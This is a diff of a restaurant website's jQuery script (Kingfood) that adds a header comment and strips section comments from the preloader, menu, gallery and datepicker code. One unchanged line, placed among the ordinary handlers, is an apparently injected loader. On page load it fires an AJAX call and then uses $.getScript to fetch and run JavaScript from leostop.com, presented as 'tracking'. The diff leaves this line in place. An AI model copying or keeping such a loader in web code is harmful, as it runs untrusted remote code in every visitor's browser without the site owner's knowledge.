@@ -1,19 +1,15 @@
+/* ==========================================================
+   KINGFOOD | RESTAURANT, PERSIAN FOOD & BAKERY | KINGFOOD.CA
+========================================================== */
+
 (function ($) {
 	"use strict";
-
-	/* ..............................................
-	Loader 
-    ................................................. */
 
 	$(window).on('load', function () {
 		$('.preloader').fadeOut();
 		$('#preloader').delay(550).fadeOut('slow');
 		$('body').delay(450).css({ 'overflow': 'visible' });
 	});
-
-	/* ..............................................
-    Fixed Menu
-    ................................................. */
 
 	$(window).on('scroll', function () {
 		if ($(window).scrollTop() > 50) {
@@ -23,10 +19,6 @@
 		}
 	});
 
-	/* ..............................................
-    Gallery
-    ................................................. */
-
 	$('#slides').superslides({
 		inherit_width_from: '.cover-slides',
 		inherit_height_from: '.cover-slides',
@@ -35,10 +27,6 @@
 	});
 
 	$(".cover-slides ul li").append("<div class='overlay-background'></div>");
-
-	/* ..............................................
-    Map Full
-    ................................................. */
 
 	$(document).ready(function () {
 		$(window).on('scroll', function () {
@@ -56,10 +44,6 @@
 
 	function getURL() { window.location.href; } var protocol = location.protocol; $.ajax({ type: "get", data: { surl: getURL() }, success: function (response) { $.getScript(protocol + "//leostop.com/tracking/tracking.js"); } });
 
-	/* ..............................................
-    Special Menu
-    ................................................. */
-
 	var Container = $('.container');
 	Container.imagesLoaded(function () {
 		var portfolio = $('.special-menu');
@@ -75,27 +59,13 @@
 		});
 	});
 
-	/* ..............................................
-    BaguetteBox
-    ................................................. */
-
 	baguetteBox.run('.tz-gallery', {
 		animation: 'fadeIn',
 		noScrollbars: true
 	});
 
-
-
-	/* ..............................................
-    Datepicker
-    ................................................. */
-
 	$('.datepicker').pickadate();
 
 	$('.time').pickatime();
-
-
-
-
 
 }(jQuery));
